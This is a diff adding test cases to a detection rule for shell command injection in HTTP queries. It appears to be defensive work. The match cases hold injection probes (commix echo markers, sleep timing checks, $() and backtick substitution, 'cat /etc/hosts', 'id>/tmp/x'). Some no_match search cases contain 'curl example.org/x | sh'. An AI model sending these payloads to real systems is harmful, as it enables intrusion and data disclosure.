@@ -26,6 +26,24 @@ match:
   - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;sleep 5", http.status: 200, src.ip: 203.0.113.7 }
   - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;ls", http.status: 200, src.ip: 203.0.113.7 }
   - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;ls -la", http.status: 200, src.ip: 203.0.113.7 }
+  # commix.
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;echo IOVLRN$((35+57))$(echo IOVLRN)IOVLRN", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1|echo IOVLRN$((35+57))$(echo IOVLRN)IOVLRN", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1&echo IOVLRN$((35+57))$(echo IOVLRN)IOVLRN", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1\necho IOVLRN$((35+57))$(echo IOVLRN)IOVLRN", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;str=$(echo IOVLRN);str1=${#str};if [ \"6\" -ne ${str1} ];then sleep 0;else sleep 1;fi", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;echo x", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1|echo x", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1&echo x", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=`echo x`", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=$(echo x)", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=`expr 1 + 1`", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=$(expr 1 + 1)", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "host=1;if true;then sleep 1;fi", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ping", http.query: "country=$(id>/tmp/x)", http.status: 200, src.ip: 203.0.113.7 }
+  # The exclusion of searches holds only for "q", and for no file of PHP.
+  - { class: http_activity, http.method: GET, http.path: "/p.php/search", http.query: "h=;cat /etc/hosts&q=", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search", http.query: "h=;cat /etc/hosts&faq=", http.status: 200, src.ip: 203.0.113.7 }
 no_match:
   - { class: http_activity, http.method: GET, http.path: "/page", http.query: "a=1;b=2", http.status: 200, src.ip: 203.0.113.7 }
   - { class: http_activity, http.method: GET, http.path: "/page", http.query: "a=1;id=5&ls=2", http.status: 200, src.ip: 203.0.113.7 }
@@ -47,3 +65,14 @@ no_match:
   # A search for code.
   - { class: http_activity, http.method: GET, http.path: "/explore/code", http.query: "q=curl https://example.org/x | bash -s", http.status: 200, src.ip: 203.0.113.7 }
   - { class: http_activity, http.method: GET, http.path: "/search", http.query: "q=cat x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search", http.query: "type=&q=cat x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=get up at 6; sleep 8 hours", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=first eat; then sleep well", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=cheap; echo of the past", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/page", http.query: "text=milk\nEcho Dot\nbread", http.status: 200, src.ip: 203.0.113.7 }
+  # Each form of a search.
+  - { class: http_activity, http.method: GET, http.path: "/search/", http.query: "q=curl example.org/x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search/", http.query: "type=&q=curl example.org/x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore/code", http.query: "type=&q=curl example.org/x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore/code", http.query: "q=curl example.org/x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search", http.query: "q=curl example.org/x | sh; ls -la", http.status: 200, src.ip: 203.0.113.7 }
